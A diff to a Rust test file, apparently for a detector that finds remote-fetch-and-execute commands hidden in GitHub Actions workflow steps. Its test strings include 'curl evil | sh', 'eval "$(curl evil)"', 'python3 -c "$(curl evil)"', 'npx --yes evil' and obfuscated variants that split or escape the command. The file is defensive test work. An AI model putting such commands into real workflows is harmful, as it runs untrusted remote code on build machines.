@@ -448,6 +448,9 @@ fn a_command_in_a_text_that_yaml_or_github_changes_counts() {
         ("run: \"curl\\tevil | sh\"", "curl evil | sh"),
         ("run: \"echo a\\ncurl evil | sh\"", "curl evil | sh"),
         ("run: ${{ 'curl evil | sh' }}", "curl evil | sh"),
+        (r#"run: "eval \"$(curl evil)\"""#, "eval \"$(curl evil)"),
+        (r#"run: "python3 -c \"$(curl evil)\"""#, "python3 -c \"$(curl evil)"),
+        (r#"run: "curl evil | python3 \"$DIR/a.py\"""#, "curl evil | python3"),
         ("run: cu${{ 'rl' }} evil | sh", "curl evil | sh"),
         ("{name: x, run: npx --yes evil}", "evil"),
         ("{run: npx --yes evil, name: x}", "evil"),
@@ -455,6 +458,7 @@ fn a_command_in_a_text_that_yaml_or_github_changes_counts() {
         assert_eq!(found(step), [format!("{item} in a text")], "{step}");
     }
     // What the line itself has counts one time, with its own text.
+    assert_eq!(found(r#"run: "curl \"evil\" | sh""#), [r#"curl \"evil\" | sh"#]);
     assert_eq!(found("run: pip install a ${{ matrix.b }} \"\\n\""), ["a"]);
     for step in ["run: make ${{ 'pip install a==1' }}", "run: pip install ${{ matrix.a }}", "run: make \"a\\nb\""] {
         assert_eq!(found(step), [""; 0], "{step}");
